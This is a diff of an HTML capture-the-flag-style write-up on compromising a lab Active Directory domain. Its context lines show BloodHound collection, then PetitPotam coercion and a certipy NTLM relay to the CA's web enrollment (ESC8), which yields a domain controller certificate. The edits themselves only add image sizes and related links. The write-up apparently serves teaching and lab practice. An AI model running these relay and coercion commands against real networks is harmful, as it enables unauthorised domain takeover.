@@ -201,7 +201,7 @@ jsmith · clocke · tclarke · jbradford · amoss</span>
     <div>
       <h3>BloodHound finds a write edge to a second user</h3>
       <p>NetExec's BloodHound collector produced a zip that loaded with no nodes. RustHound-CE worked, and showed <code>jtrueblood</code> with <strong>GenericWrite</strong> on <code>bbrown</code>.</p>
-      <figure><img src="img/02-bloodhound-genericwrite.png" alt="BloodHound graph: jtrueblood has GenericWrite on bbrown, and Domain Users can enroll on shadow-DC01-CA" loading="lazy"><figcaption>Fig. 1 · jtrueblood → GenericWrite → bbrown</figcaption></figure>
+      <figure><img width="1695" height="323" src="img/02-bloodhound-genericwrite.png" alt="BloodHound graph: jtrueblood has GenericWrite on bbrown, and Domain Users can enroll on shadow-DC01-CA" loading="lazy"><figcaption>Fig. 1 · jtrueblood → GenericWrite → bbrown</figcaption></figure>
       <div class="term"><div class="bar"><span>targeted kerberoast</span><button class="cp">copy</button></div><pre><span class="p">$</span> rusthound-ce -d shadow.gate -u jtrueblood@shadow.gate -p '&lt;jtrueblood_pass&gt;' -o ./loot/ -z
 <span class="bad">WARN ESC8 detected on DC01.shadow.gate, Web Enrollment exposed over HTTP without EPA</span>  <span class="c"># ← read this</span>
 <span class="p">$</span> nxc ldap $target -u jtrueblood -p '&lt;jtrueblood_pass&gt;' \
@@ -225,7 +225,7 @@ jsmith · clocke · tclarke · jbradford · amoss</span>
       </div>
 
       <p>The relay itself took a few tries. Certipy needs root to listen on 445. Then it relayed fine but couldn't build the request:</p>
-      <figure><img src="img/04-relay-empty-username-redacted.png" alt="certipy relay output: relayed NTLM authentication returned an empty username, use -subject; below, nxc coerce_plus reports PetitPotam vulnerable" loading="lazy"><figcaption>Fig. 2 · relayed, but “empty username … Use '-subject'” (password redacted)</figcaption></figure>
+      <figure><img width="957" height="1050" src="img/04-relay-empty-username-redacted.png" alt="certipy relay output: relayed NTLM authentication returned an empty username, use -subject; below, nxc coerce_plus reports PetitPotam vulnerable" loading="lazy"><figcaption>Fig. 2 · relayed, but “empty username … Use '-subject'” (password redacted)</figcaption></figure>
       <div class="term"><div class="bar"><span>two terminals</span><button class="cp">copy</button></div><pre><span class="c"># terminal 1: relay listener</span>
 <span class="p">$</span> sudo certipy relay -target http://DC01.shadow.gate \
     -template DomainController -subject CN='shadow-DC01-CA'
@@ -235,7 +235,7 @@ jsmith · clocke · tclarke · jbradford · amoss</span>
 [+] OK! Using unpatched function!</span>
 <span class="hit">[+] Attack worked!</span></pre></div>
       <p>The working run changed three things together: it added <code>-subject</code> and the <code>DomainController</code> template, targeted the hostname instead of the IP, and coerced with PetitPotam.py instead of NetExec's <code>coerce_plus</code>. The error message points at <code>-subject</code> as the one that mattered.</p>
-      <figure><img src="img/05-relay-dc01-cert-petitpotam.png" alt="certipy relay issues a certificate with request ID 18 for DNS host name DC01.shadow.gate and saves dc01.pfx; below, PetitPotam reports Attack worked" loading="lazy"><figcaption>Fig. 3 · request ID 18 → dc01.pfx for DC01.shadow.gate</figcaption></figure>
+      <figure><img width="953" height="1041" src="img/05-relay-dc01-cert-petitpotam.png" alt="certipy relay issues a certificate with request ID 18 for DNS host name DC01.shadow.gate and saves dc01.pfx; below, PetitPotam reports Attack worked" loading="lazy"><figcaption>Fig. 3 · request ID 18 → dc01.pfx for DC01.shadow.gate</figcaption></figure>
       <div class="why"><b>Why it worked</b>Any domain user can make DC01 authenticate over MS-EFSR. The CA accepts NTLM over HTTP without Extended Protection, so it can't tell the login was forwarded. DC01's own credentials enrolled a domain controller certificate for me.</div>
     </div>
   </div>
@@ -280,6 +280,14 @@ jsmith · clocke · tclarke · jbradford · amoss</span>
     <li>“ESC2/ESC3 Target Template” describes a template you'd use with an enrollment agent certificate. It's not a finding on its own.</li>
     <li>If one BloodHound collector gives an empty graph, try another before assuming the domain is empty.</li>
   </ul>
+</section>
+
+<section id="more"><span class="eyebrow">Keep reading</span><h2>Related case files</h2>
+<ul>
+<li><a href="/writeups/arasaka/">Arasaka: Kerberoasting and ACL abuse to ADCS ESC1</a></li>
+<li><a href="/writeups/kitsune/">Kitsune: ADCS ESC13, DPAPI and gMSA to Domain Admin</a></li>
+<li><a href="/writeups/attacktive-directory/">Attacktive Directory: AS-REP roasting to DCSync</a></li>
+</ul>
 </section>
 
 <footer>
